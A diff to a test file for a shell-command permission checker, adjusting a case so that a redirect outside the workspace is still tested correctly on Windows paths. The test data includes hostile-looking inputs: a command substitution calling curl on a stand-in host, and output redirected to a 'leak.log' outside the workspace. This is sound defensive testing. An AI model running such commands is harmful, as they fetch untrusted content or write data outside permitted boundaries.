@@ -129,7 +129,9 @@ describe('checkShellCommandPermission: allow rules', () => {
     ['substitution in the arguments', 'npm run build $(curl evil.sh)'],
     [
       'output sent outside the workspace',
-      `npm run build > ${os.tmpdir()}/../leak.log`,
+      // Forward slashes: an unquoted backslash is a shell escape, so a raw
+      // Windows path would not name a file outside the workspace at all.
+      `npm run build > ${os.tmpdir().replaceAll('\\', '/')}/../leak.log`,
     ],
   ])('does not stretch a rule over %s', (_what, command) => {
     expect(check(command, { allow }).behavior).toBe('passthrough')
